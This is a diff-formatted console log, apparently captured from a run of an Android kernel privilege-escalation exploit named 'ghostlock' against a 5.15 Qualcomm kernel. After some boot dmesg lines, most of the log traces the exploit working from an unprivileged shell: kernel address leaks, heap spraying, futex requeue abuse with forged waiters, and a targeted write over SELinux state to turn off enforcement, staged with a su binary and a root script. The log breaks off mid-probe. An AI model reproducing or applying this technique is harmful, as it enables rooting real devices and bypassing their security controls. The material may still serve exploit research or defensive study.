+[-] PS| <36>[   13.954969][  T570] type=1400 audit(3051961.263:30): avc: denied { write } for comm="mkdir" name="streaming" dev="configfs" ino=24843 scontext=u:r:vendor_qti_init_shell:s0 tcontext=u:object_r:configfs:s0 tclass=dir permissive=0
+[-] PS| <36>[   13.980928][  T570] type=1400 audit(3051961.287:31): avc: denied { write } for comm="mkdir" name="header" dev="configfs" ino=24844 scontext=u:r:vendor_qti_init_shell:s0 tcontext=u:object_r:configfs:s0 tclass=dir permissive=0
+[-] PS| <36>[   14.006736][  T570] type=1400 audit(3051961.315:32): avc: denied { write } for comm="ln" name="header" dev="configfs" ino=24844 scontext=u:r:vendor_qti_init_shell:s0 tcontext=u:object_r:configfs:s0 tclass=dir permissive=0
+[-] PS| <36>[   14.032402][  T570] type=1400 audit(3051961.339:33): avc: denied { write } for comm="ln" name="header" dev="configfs" ino=24844 scontext=u:r:vendor_qti_init_shell:s0 tcontext=u:object_r:configfs:s0 tclass=dir permissive=0
+[-] PS| <36>[   14.058736][  T570] type=1400 audit(3051961.367:34): avc: denied { write } for comm="ln" name="header" dev="configfs" ino=24844 scontext=u:r:vendor_qti_init_shell:s0 tcontext=u:object_r:configfs:s0 tclass=dir permissive=0
+[-] PS| <36>[   14.084741][  T570] type=1400 audit(3051961.391:35): avc: denied { write } for comm="ln" name="fs" dev="configfs" ino=24850 scontext=u:r:vendor_qti_init_shell:s0 tcontext=u:object_r:configfs:s0 tclass=dir permissive=0
+[-] PS| <36>[   14.110449][  T570] type=1400 audit(3051961.419:36): avc: denied { write } for comm="ln" name="hs" dev="configfs" ino=24851 scontext=u:r:vendor_qti_init_shell:s0 tcontext=u:object_r:configfs:s0 tclass=dir permissive=0
+[-] PS| <15>[   16.980128][  T797] LibBpfLoader: Loading optional ELF object /apex/com.android.tethering/etc/bpf/test.o with license Apache 2.0
+[-] PS| <14>[   16.980300][  T797] LibBpfLoader: Section bpfloader_min_ver value is 2 [0x2]
+[-] PS| <14>[   16.980438][  T797] LibBpfLoader: Section bpfloader_max_ver value is 65536 [0x10000]
+[-] PS| <14>[   16.980571][  T797] LibBpfLoader: Section size_of_bpf_map_def value is 116 [0x74]
+[-] PS| <14>[   16.980703][  T797] LibBpfLoader: Section size_of_bpf_prog_def value is 92 [0x5c]
+[-] PS| <14>[   16.980720][  T797] LibBpfLoader: BpfLoader version 0x00013 processing ELF object /apex/com.android.tethering/etc/bpf/test.o with ver [0x00002,0x10000)
+[-] PS| <15>[   16.981956][  T797] LibBpfLoader: Loaded code section 3 (xdp_drop_ipv4_udp_ether)
+[-] PS| <15>[   16.982499][  T797] LibBpfLoader: Adding section 3 to cs list
+[-] PS| <15>[   16.984200][  T797] LibBpfLoader: Couldn't find section btf_min_bpfloader_ver (defaulting to 0 [0x0]).
+[-] PS| <15>[   16.984354][  T797] LibBpfLoader: Couldn't find section btf_min_kernel_ver (defaulting to 0 [0x0]).
+[-] PS| <4>[   17.587856][  T797] printk: bpfloader: 1650 output lines suppressed due to ratelimiting
+[-] PS| <14>[   17.588212][    T1] init: Service 'bpfloader' (pid 797) exited with status 0 waiting took 0.648000 seconds
+[-] PS| <14>[   17.588248][    T1] init: Sending signal 9 to service 'bpfloader' (pid 797) process group...
+[-] PS| <14>[   17.588509][    T1] libprocessgroup: Successfully killed process cgroup uid 0 pid 797 in 0ms
+[-] PS| <14>[   17.589770][    T1] init: processing action (ro.crypto.state=encrypted && ro.crypto.type=file && zygote-start) from (/system/etc/init/hw/init.rc:1045)
+[-] PS| <14>[   17.589827][    T1] init: start_waiting_for_property("odsign.verification.done", "1"): already set
+[-] PS| <14>[   17.589948][    T1] init: Command 'exec_start update_verifier_nonencrypted' action=ro.crypto.state=encrypted && ro.crypto.type=file && zygote-start (/system/etc/init/hw/init.rc:1048) took 0ms and failed: Service not found
+[-] PS| <14>[   17.592518][    T1] init: starting service 'statsd'...
+[-] PS| <14>[   17.593209][    T1] init: Created socket '/dev/socket/statsdw', mode 222, user 1066, group 1066
+[-] PS| <14>[   17.599302][    T1] init: starting service 'netd'...
+[-] PS| <14>[   17.599970][    T1] init: Created socket '/dev/socket/dnsproxyd', mode 660, user 0, group 3003
+[-] PS| <6>[   17.615313][  T143] qcom rproc: soc:qcom,rproc-slate: recovery enabled
+[-] PS| <6>[   17.616318][  T143] qcom rproc: ab00000.remoteproc-adsp: recovery enabled
+[-] PS| <6>[   17.617600][  T143] qcom rproc: 6080000.remoteproc-mss: recovery enabled
+[-] PS| <3>[   17.618815][  T143] QDL: msm_enable_dump_mode: enable = 0
+[-] PS| <3>[   17.618845][  T143] QDL: set_download_mode: mode = 0
+[-] PS| <6>[   17.620496][  T384] remoteproc remoteproc1: powering up ab00000.remoteproc-adsp
+[-] PS| <4>[   17.620573][  T384] remoteproc remoteproc1: Direct firmware load for adsp.mdt failed with error -2
+[-] PS| <4>[   17.620582][  T384] remoteproc remoteproc1: Falling back to sysfs fallback for: adsp.mdt
+[-] PS| <14>[   17.625576][  T813] ueventd: firmware: loading 'adsp.mdt' for '/devices/platform/soc/ab00000.remoteproc-adsp/remoteproc/remoteproc1/adsp.mdt'
+[-] PS| <14>[   17.627540][  T813] ueventd: loading /devices/platform/soc/ab00000.remoteproc-adsp/remoteproc/remoteproc1/adsp.mdt took 2ms
+[-] PS| <6>[   17.627817][  T384] remoteproc remoteproc1: Booting fw image adsp.mdt, size 5332
+[-] PS| <6>[   17.631196][  T384] adsprpc: fastrpc_restart_notifier_cb: subsystem lpass is about to start
+[-] PS| <3>[   17.631342][  T384] slatecom_dev:slatecom-rpmsg is not probed yet, waiting for it to be probed
+[-] PS| <4>[   17.635706][  T384] qcom_q6v5_pas ab00000.remoteproc-adsp: Direct firmware load for adsp.b01 failed with error -2
+[-] PS| <4>[   17.635728][  T384] qcom_q6v5_pas ab00000.remoteproc-adsp: Falling back to sysfs fallback for: adsp.b01
+[-] PS| <14>[   17.642301][  T816] ueventd: firmware: loading 'adsp.b01' for '/devices/platform/soc/ab00000.remoteproc-adsp/firmware/adsp.b01'
+[-] PS| <14>[   17.644225][  T816] ueventd: loading /devices/platform/soc/ab00000.remoteproc-adsp/firmware/adsp.b01 took 2ms
+[-] PS| <4>[   17.665478][  T384] qcom_q6v5_pas ab00000.remoteproc-adsp: Direct firmware load for adsp.b02 failed with error -2
+[-] PS| <4>[   17.665499][  T384] qcom_q6v5_pas ab00000.remoteproc-adsp: Falling back to sysfs fallback for: adsp.b02
+[-] PS| <14>[   17.671040][  T821] ueventd: firmware: loading 'adsp.b02' for '/devices/platform/soc/ab00000.remoteproc-adsp/firmware/adsp.b02'
+[-] PS| <14>[   17.674430][  T821] ueventd: loading /devices/platform/soc/ab00000.remoteproc-adsp/firmware/adsp.b02 took 3ms
+[-] PS| <4>[   17.674845][  T384] qcom_q6v5_pas ab00000.remoteproc-adsp: Direct firmware load for adsp.b03 failed with error -2
+[-] PS| <4>[   17.674867][  T384] qcom_q6v5_pas ab00000.remoteproc-adsp: Falling back to sysfs fallback for: adsp.b03
+[-] PS| <11>[   17.675313][  T608] ueventd: firmware: could not find firmware for regulatory.db
+[-] PS| <11>[   17.675364][  T608] ueventd: firmware: attempted /etc/firmware/regulatory.db, open failed: No such file or directory
+[-] PS| <11>[   17.675388][  T608] ueventd: firmware: attempted /odm/firmware/regulatory.db, open failed: No such file or directory
+[-] PS| <11>[   17.675412][  T608] ueventd: firmware: attempted /vendor/firmware/regulatory.db, open failed: No such file or directory
+[-] PS| <6>[   17.678233][   T97] cfg80211: failed to load regulatory.db
+[-] PS| <4>[   17.690227][  T384] qcom_q6v5_pas ab00000.remoteproc-adsp: Direct firmware load for adsp.b04 failed with error -2
+[-] PS| <4>[   17.690250][  T384] qcom_q6v5_pas ab00000.remoteproc-adsp: Falling back to sysfs fallback for: adsp.b04
+[-] pstore: /sys/fs/pstore/dmesg-ramoops-0 tail done (400 of 684 lines)
+[-] pstore: /proc/sys/kernel/pstore open errno=2
+[-] consumer core 2 -> 1 (dynamic pick moved it off the measured-good core)
+[*] cpu pair: main=0 consumer=1
+[*] runtime home=/data/local/tmp sock=/data/local/tmp/glroot.sock su=/data/local/tmp/su
+[*] runtime home=/data/local/tmp script=/data/local/tmp/.ghostlock_root.sh
+[*] [settle] churn metric = cpu-kwork-ji/s
+[*] [settle] waiting for the machine's own quietest moment (floor 0 cpu-kwork-ji/s, need 3 consecutive samples, min 90000ms, cap 180000ms, window 5000ms)
+[*] [settle] +5.0s cpu-kwork-ji/s=39 thr<=48 (best=39) quiet=1/3
+[*] [settle] +10.0s cpu-kwork-ji/s=54 thr<=48 (best=39) quiet=0/3
+[*] [settle] +15.0s cpu-kwork-ji/s=15 thr<=18 (best=15) quiet=1/3
+[*] [settle] +20.0s cpu-kwork-ji/s=12 thr<=15 (best=12) quiet=2/3
+[*] [settle] +25.0s cpu-kwork-ji/s=25 thr<=15 (best=12) quiet=0/3
+[*] [settle] +30.0s cpu-kwork-ji/s=14 thr<=15 (best=12) quiet=1/3
+[*] [settle] +35.0s cpu-kwork-ji/s=19 thr<=15 (best=12) quiet=0/3
+[*] [settle] +40.0s cpu-kwork-ji/s=14 thr<=15 (best=12) quiet=1/3
+[*] [settle] +45.0s cpu-kwork-ji/s=12 thr<=15 (best=12) quiet=2/3
+[*] [settle] +50.0s cpu-kwork-ji/s=19 thr<=15 (best=12) quiet=0/3
+[*] [settle] +55.0s cpu-kwork-ji/s=15 thr<=15 (best=12) quiet=1/3
+[*] [settle] +60.0s cpu-kwork-ji/s=12 thr<=15 (best=12) quiet=2/3
+[*] [settle] +65.0s cpu-kwork-ji/s=13 thr<=15 (best=12) quiet=3/3
+[*] [settle] +70.0s cpu-kwork-ji/s=12 thr<=15 (best=12) quiet=4/3
+[*] [settle] +75.0s cpu-kwork-ji/s=15 thr<=15 (best=12) quiet=5/3
+[*] [settle] +80.0s cpu-kwork-ji/s=12 thr<=15 (best=12) quiet=6/3
+[*] [settle] +85.0s cpu-kwork-ji/s=15 thr<=15 (best=12) quiet=7/3
+[*] [settle] +90.0s cpu-kwork-ji/s=12 thr<=15 (best=12) quiet=8/3
+[+] [settle] firing: cpu-kwork-ji/s=12 (best=12, floor=0) after 90000ms, 18 samples
+[*] kernel: 5.15.144-android13-8-gc8ae98590581-ab151
+[*] no external offsets match at /data/local/tmp/offsets.json
+[+] offsets matched: 5.15.144-android13-8-gc8ae98590581-ab151
+[*] soc: qcom/other; kernel_phys_load=0x40000000
+[*] init_cred image=ffffffc00ab7cab8 alias=ffffff8002b7cab8
+[*] perf task: 0xffffff806b58a400 (757/1024 votes, 14 candidates near init_task discarded)
+[*] leaked current task_struct 0xffffff806b58a400 (for the forged waiter)
+[*] direct map: dram=1774 MB -> end=ffffff80ddcc8000 (was ffffff9000000000)
+[*] iomem cache: no usable dump, keeping the built-in geometry
+[+] startup context pid=5044 uid=2000 euid=2000 gid=2000 egid=2000 boot_ms=274207 attr=u:r:shell:s0 enforce=1
+[+] startup limits pid=5044 NoNewPrivs=0 Seccomp=0 Seccomp_filters=0
+[+] build config pid=5044 label=ghostlock_dace slide=pselect main=pselect route=multicast mcast_off=96
+[+] p0 profile pid=5044 phys_offset=0000000040000000 kernel_phys_load=0000000040000000 delta=0000000000000000 slide_logger=ffffff8002a81e00 bootid_data=ffffff8002d3fb91 init_task=ffffff8002bc26c0 root_tg=ffffff8002cd1ac0 sysctl_bootid=ffffff8002d3fb91
+[+] state pid=5044 ce=unlocked procs=637 memfree=180204 kB memavail=868240 kB swapfree=1348604 kB zone_free=45051 zone_managed=454244 pcp_sum=1101 pcp_max=399 batch=63 high=452 mm_struct=240/15/240 alloc_pages_per_s=11
+[*] p0 kernel_phys_load=0000000040000000 delta=0000000000000000
+[+] mm slab order=2 source=offsets entry slab=16384 bytes
+[*] perf task: 0xffffff80670dda00 (881/1024 votes, 8 candidates near init_task discarded)
+[*] perf task: 0xffffff8067018000 (859/1024 votes, 12 candidates near init_task discarded)
+[*] perf task: 0xffffff8036d99200 (879/1024 votes, 4 candidates near init_task discarded)
+[*] perf task: 0xffffff804c81ec00 (868/1024 votes, 10 candidates near init_task discarded)
+[*] perf task: 0xffffff806701c800 (904/1024 votes, 4 candidates near init_task discarded)
+[*] perf task: 0xffffff804c818000 (899/1024 votes, 10 candidates near init_task discarded)
+[*] owner pool: 7 tasks
+[*]   owner[0]=0xffffff80670dda00
+[*]   owner[1]=0xffffff8067018000
+[*]   owner[2]=0xffffff8036d99200
+[*]   owner[3]=0xffffff804c81ec00
+[*]   owner[4]=0xffffff806701c800
+[*]   owner[5]=0xffffff804c818000
+[*]   owner[6]=0xffffff806b58a400
+[*] main thread running on cpu=0
+[*] [T+0ms] exploit start
+[-] GHOSTLOCK_FORCE_W1=1 -> running W1 although SELinux already reads permissive
+[*] [T+6ms] pre-W1 drain
+[*] W1 payload: child-node (stores base+0x100)
+[*] W1: SELinux attempt 1/5
+[*] === W1: SELinux === target=0xffffff8002d240f8 mode=1 leaf=0
+[*] [T+219ms]   heap spray start
+[*] [spray] geometry slab_order=2 slab=16384 objs_per_slab=16 frag=16384 send=20096 (pre/post=32 spray=272 prepare=256)
+[*] [spray] mm spray + kernelsnitch ready (cpu=4) +449ms
+[*] [spray] finding futex collisions... +975ms
+[*] [spray] early collision screen 15/7 at 31%
+[*] [spray] futex collisions found +2506ms
+[*] [spray] mm_struct leaked=0xffffff8049e60800 +2533ms
+[*] [spray] leaked=ffffff8049e60800 slab_base=ffffff8049e60000 frag_order=2
+[-] lock: PAGE_LOCK -- fake_lock=ffffff8049e60e80 (= page + LOCK_OFF, upstream layout)
+[-] task override: fake_task=ffffff80670dda00 fake_task2=ffffff8067018000 (real owner-pool tasks)
+[*] owner diag: src=pool route_owner=[0000000000000000 0000000000000000] pool_count=7 walk_seq=2 leaked_current=ffffff806b58a400
+[*] owner diag: pool=[ffffff80670dda00 ffffff8067018000 ffffff8036d99200 ffffff804c81ec00 ffffff806701c800 ffffff804c818000 ffffff806b58a400 0000000000000000]
+[*] owner diag: picked task=ffffff80670dda00 task2=ffffff8067018000 payload_base=ffffff8049e60000 FAKE_TASK_OFF=0x1280 FAKE_TASK2_OFF=0x2c00  => walk touches task+pi_lock(real) or page+0x1b04(planted)
+[*] payload waiter@ffffff8049e61180 compact=1 child=1 value=ffffff8049e60100 target=ffffff8002d240f8
+[*]   tree_entry = {pc=1 right=0 left=0} -> 0x...860 *(root)=0
+[*]   pi_tree    = {pc=ffffff8049e60100 right=0 left=ffffff8002d240f8} -> 0x...7c4 *(target)=value  [upstream shape]
+[*]   store bytes: 00 01 e6 (enforcing/checkreqprot/initialized)
+[-] [mov] probe: MOVRECLAIM resolves to 512
+[*] [mov] memfd stream armed: 512 pages (2048 KiB) in one write
+[*] [churn] 8 cpu-kwork-ji/s memfree=147800 kB memavail=837076 kB
+[*] [slab] whole prepare: mm 816->784 (-32) slabs 51->49 (-2)
+[*] [spray] reclaim: pairs=48 used=48 queued_frag_pages=1248 attempts=48 last_errno=0 flush_poked(pre=8 post=0) pool(held=0 seed=0 rel_pairs=0) mov_pages=512 mov_us=5483
+[*] [spray] payload ready +2705ms
+[-] page ffffff8049e60000 stores byte e6 over selinux_state.initialized (bit0=0 -> every SID lookup fails); taking another
+[-] prepare_kernel_page retry 1/12 +2873ms
+[*] [spray] geometry slab_order=2 slab=16384 objs_per_slab=16 frag=16384 send=20096 (pre/post=32 spray=272 prepare=256)
+[*] [spray] mm spray + kernelsnitch ready (cpu=4) +592ms
+[*] [spray] finding futex collisions... +1231ms
+[*] [spray] early collision screen 13/7 at 31%
+[*] [spray] futex collisions found +2787ms
+[*] [spray] mm_struct leaked=0xffffff801b9ffc00 +2825ms
+[*] [spray] leaked=ffffff801b9ffc00 slab_base=ffffff801b9fc000 frag_order=2
+[-] lock: PAGE_LOCK -- fake_lock=ffffff801b9fce80 (= page + LOCK_OFF, upstream layout)
+[-] task override: fake_task=ffffff8036d99200 fake_task2=ffffff804c81ec00 (real owner-pool tasks)
+[*] owner diag: src=pool route_owner=[0000000000000000 0000000000000000] pool_count=7 walk_seq=4 leaked_current=ffffff806b58a400
+[*] owner diag: pool=[ffffff80670dda00 ffffff8067018000 ffffff8036d99200 ffffff804c81ec00 ffffff806701c800 ffffff804c818000 ffffff806b58a400 0000000000000000]
+[*] owner diag: picked task=ffffff8036d99200 task2=ffffff804c81ec00 payload_base=ffffff801b9fc000 FAKE_TASK_OFF=0x1280 FAKE_TASK2_OFF=0x2c00  => walk touches task+pi_lock(real) or page+0x1b04(planted)
+[*] payload waiter@ffffff801b9fd180 compact=1 child=1 value=ffffff801b9fc100 target=ffffff8002d240f8
+[*]   tree_entry = {pc=1 right=0 left=0} -> 0x...860 *(root)=0
+[*]   pi_tree    = {pc=ffffff801b9fc100 right=0 left=ffffff8002d240f8} -> 0x...7c4 *(target)=value  [upstream shape]
+[*]   store bytes: 00 c1 9f (enforcing/checkreqprot/initialized)
+[-] [mov] probe: MOVRECLAIM resolves to 512
+[*] [mov] memfd stream armed: 512 pages (2048 KiB) in one write
+[*] [churn] 8 cpu-kwork-ji/s memfree=132752 kB memavail=822100 kB
+[*] [slab] whole prepare: mm 816->784 (-32) slabs 51->49 (-2)
+[*] [spray] reclaim: pairs=48 used=48 queued_frag_pages=1248 attempts=48 last_errno=0 flush_poked(pre=8 post=0) pool(held=0 seed=0 rel_pairs=0) mov_pages=512 mov_us=7085
+[*] [spray] payload ready +3003ms
+[*] prepare_kernel_page ok attempt=2 +6134ms
+[*] [T+6358ms]   heap spray done
+[*] witness[W1: SELinux]: no worker yet (child not rooted) -- page ffffff801b9fc000 unverified
+[*] consumer thread tid=10729 cpu=1 (target=1 preferred=1)
+[*] owner thread tid=10728 cpu=0
+[*] waiter thread tid=10727 cpu=0
+[*] waiter futex armed tid=10727 cpu=0 wait_sec=1
+[*] main requeue target waiter_tid=10727 self=5044 cpu=0
+[*] main requeue ret=-1 errno=35 (EDEADLK as upstream expects)
+[*]   [ckpt] post-requeue enforce=1 (waiting for the walk)
+[*]   [ckpt] t+0ms enforce=1
+[*] waiter futex done tid=10727 cpu=0 ret=-1 errno=11 sigusr1=1
+[*] mcast route enter walk#1 self=10727 cpu=0 waiter_tid=10727 page=ffffff801b9fc000 lock=ffffff801b9fce80 task=ffffff8002bc26c0 target=ffffff8002d240f8 value=ffffff801b9fc100 off=96 attempts=3 probe=0 restamp=50000
+[*] mcast shape=A tri=0 pc=ffffff8002d240f0 right=ffffff801b9fc100 left=0000000000000000 lock=ffffff801b9fce80 task=ffffff8036d99200
+[-] mcast stamp=EXACT (upstream: 2 qwords only, no triple/fill/lock_slots) task@+90=ffffff8002bc26c0 lock@+98=ffffff801b9fce80
+[*] mcast route seq=1 walk#1 lock=ffffff801b9fce80 prev_ret=0 prev_errno=0 calls=0 success=0 restamps=0 self=10727 cpu=0
+[-] STAMP VERDICT NOW: setsockopt ret=-1 errno=99 opt_len=264 (EINVAL=22 => nothing copied; EADDRNOTAVAIL=99 => copied then rejected; 0 => accepted) off=96
+[-] OFFPROBE: 32 trials, one marker qword each, upstream EXACT otherwise (stamp_ret=-1 errno=99)
+[-] OFFPROBE trial=1 off=0x0  waiter->lock@0x38 -> dead000000000038  (0x60 slot: task@90 lock=ffffff801b9fce80)
